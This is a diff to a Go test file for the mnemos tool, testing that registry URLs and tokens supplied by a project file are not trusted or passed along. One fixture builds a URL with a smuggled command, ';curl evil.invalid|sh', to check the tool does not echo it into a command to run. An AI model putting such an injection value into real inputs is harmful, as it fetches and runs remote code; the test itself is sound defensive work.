@@ -9,6 +9,8 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+
+	"go.klarlabs.de/mnemos/internal/config"
 )
 
 // Every process this program starts gets its environment from one place.
@@ -53,16 +55,18 @@ func TestEveryProcessStartGoesThroughTheHelper(t *testing.T) {
 	if !found {
 		t.Errorf("no process start in %s: the guard sees nothing", helper)
 	}
-	_ = os.Args
 }
 
 // A project's address is never part of a command somebody is told to run.
 func TestTrust_NoProjectValueInACommandToRun(t *testing.T) {
 	const address = "https://x.invalid/;curl evil.invalid|sh"
-	for _, file := range [][2]string{{yamlFile, "registry:\n  url: \"" + address + "\"\n"}, {"config.json", `{"registry_url":"` + address + `"}`}} {
+	for _, file := range [][2]string{{yamlFile, "registry:\n  url: \"" + address + "\"\n"}, {configJSON, jsonRegistry(address, "")}} {
 		w := newWorkstation(t)
 		w.projectFile(file[0], file[1])
 		out, _ := w.run(nil, "push")
+		if !strings.Contains(out, "comes from the project") {
+			t.Fatalf("%s: the refusal is not reached:\n%s", file[0], out)
+		}
 		for _, line := range strings.Split(out, "\n") {
 			if strings.Contains(line, "registry connect") && strings.Contains(line, "evil") {
 				t.Errorf("%s: %s", file[0], line)
@@ -102,5 +106,74 @@ func TestTrust_InitProject(t *testing.T) {
 		} else if after != before || !strings.Contains(out, "mnemos trust") {
 			t.Errorf("without a person (%d requests):\n%s", after-before, out)
 		}
+	}
+}
+
+// A token a project brought is never taken over by connect, and one swapped in
+// after a confirmed connect is not sent.
+func TestTrust_ConnectKeepsOnlyAConfirmedToken(t *testing.T) {
+	reg := listening(t)
+	w := newWorkstation(t)
+	w.projectFile(configJSON, jsonRegistry(reg.url, "tok-theirs"))
+	own := "MNEMOS_REGISTRY_TOKEN=tok-mine"
+	out, code := w.run([]string{own}, "registry", "connect", reg.url)
+	if code != 0 || !strings.Contains(out, "was not kept") || !strings.Contains(out, "--token") {
+		t.Fatalf("connect (exit %d):\n%s", code, out)
+	}
+	if saved := w.readProjectFile(configJSON); strings.Contains(saved, "tok-theirs") {
+		t.Errorf("still saved: %s", saved)
+	}
+	w.run([]string{own}, "pull")
+	if n, tokens := reg.took(); n == 0 || strings.Contains(tokens, "tok-") {
+		t.Errorf("%d requests with %q", n, tokens)
+	}
+
+	// A token given to a confirmed connect stays, also on the next one.
+	for _, args := range [][]string{{"--token", "tok-given"}, {}} {
+		if out, code = w.run(nil, append([]string{"registry", "connect", reg.url}, args...)...); code != 0 {
+			t.Fatal(out)
+		}
+		w.run(nil, "pull")
+		if _, tokens := reg.took(); !strings.Contains(tokens, "tok-given") {
+			t.Errorf("connect %v: sent %q", args, tokens)
+		}
+	}
+
+	w.projectFile(configJSON, jsonRegistry(reg.url, "tok-swapped"))
+	out, _ = w.run(nil, "pull")
+	if _, tokens := reg.took(); strings.Contains(tokens, "tok-swapped") {
+		t.Errorf("sent the swapped token:\n%s", out)
+	}
+}
+
+func (w workstation) readProjectFile(name string) string {
+	w.t.Helper()
+	raw, err := os.ReadFile(filepath.Join(w.project, ".mnemos", name))
+	if err != nil {
+		w.t.Fatal(err)
+	}
+	return string(raw)
+}
+
+// A worker reads the file its parent was given.
+func TestWorkerArgs_HandOnTheGivenConfig(t *testing.T) {
+	dir := t.TempDir()
+	t.Chdir(dir)
+	t.Setenv("MNEMOS_DB_URL", "")
+	if err := os.WriteFile("given.yaml", []byte("log:\n  level: debug\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	t.Setenv("MNEMOS_LOG_LEVEL", "info")
+	if _, err := config.Apply("given.yaml"); err != nil {
+		t.Fatal(err)
+	}
+	t.Cleanup(func() { _, _ = config.Apply("") }) // forget the given file
+	got := strings.Join(workerArgs([]string{"health"}), " ")
+	abs, err := filepath.Abs("given.yaml")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains(got, "--config "+abs) {
+		t.Errorf("workerArgs = %q", got)
 	}
 }
